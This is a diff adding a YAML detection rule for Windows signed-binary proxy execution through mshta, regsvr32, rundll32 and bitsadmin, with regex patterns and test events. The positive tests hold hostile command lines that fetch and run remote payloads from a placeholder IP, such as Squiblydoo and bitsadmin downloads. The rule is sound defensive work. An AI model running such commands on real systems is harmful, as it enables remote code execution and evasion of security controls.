@@ -1,0 +1,52 @@
+id: windows-lolbin-proxy-execution
+name: Signed binary proxy execution (mshta, regsvr32, rundll32, bitsadmin)
+description: >-
+  A trusted Windows binary was used to run or fetch remote or scripted code:
+  mshta with a URL or inline script, regsvr32 /i:http (Squiblydoo) or
+  scrobj.dll, rundll32 with javascript: or a DLL in a user-writable folder,
+  bitsadmin /transfer or /addfile from the internet.
+severity: high
+category: defense_evasion
+os: windows
+mitre: [T1218.005, T1218.010, T1218.011, T1197]
+tags: [lolbin]
+confidence: 0.75
+title: "{{process.name}} proxy execution on {{host}}"
+summary: "{{process.user}}: {{process.cmdline}} (parent {{process.parent_name}})"
+potential_impact: >-
+  Arbitrary code runs under a Microsoft-signed process, bypassing application
+  control and often antivirus.
+recommended_response: >-
+  Extract the URL or file referenced in the command line, analyse it and
+  block it. Investigate the parent process and user session, and isolate the
+  host if the payload is malicious.
+false_positives:
+  - Legacy line-of-business HTA applications.
+  - Some software updaters use bitsadmin; rundll32 loading DLLs from AppData is used by a few consumer applications.
+detect:
+  match:
+    category: process
+    action: process_start
+    any:
+      - process.name|basename: mshta.exe
+        process.cmdline|regex: '(https?://|javascript:|vbscript:|\\\\[a-z0-9.-]+\\)'
+      - process.name|basename: regsvr32.exe
+        process.cmdline|regex: '/i:\s*(https?://|\\\\)|scrobj\.dll'
+      - process.name|basename: rundll32.exe
+        process.cmdline|regex: 'javascript:|mshtml,\s*runhtmlapplication|\\(users\\public|appdata\\local\\temp|windows\\temp|programdata)\\[^,]+\.(dll|dat|tmp|png|jpg)\s*,'
+      - process.name|basename: bitsadmin.exe
+        process.cmdline|regex: '/(transfer|addfile)\b.*https?://'
+tests:
+  - name: each binary
+    expect: 4
+    events:
+      - {category: process, action: process_start, process: {name: mshta.exe, cmdline: "mshta.exe http://203.0.113.9/a.hta"}}
+      - {category: process, action: process_start, process: {name: regsvr32.exe, cmdline: "regsvr32 /s /n /u /i:http://203.0.113.9/f.sct scrobj.dll"}}
+      - {category: process, action: process_start, process: {name: rundll32.exe, cmdline: "rundll32.exe C:\\Users\\Public\\payload.dll,Start"}}
+      - {category: process, action: process_start, process: {name: bitsadmin.exe, cmdline: "bitsadmin /transfer job /download /priority high http://203.0.113.9/x.exe C:\\Users\\Public\\x.exe"}}
+  - name: ordinary use
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: rundll32.exe, cmdline: "rundll32.exe C:\\Windows\\system32\\shell32.dll,Control_RunDLL desk.cpl"}}
+      - {category: process, action: process_start, process: {name: regsvr32.exe, cmdline: "regsvr32 /s C:\\Program Files\\App\\comp.dll"}}
+      - {category: process, action: process_start, process: {name: mshta.exe, cmdline: "mshta.exe C:\\Program Files\\Vendor\\app.hta"}}
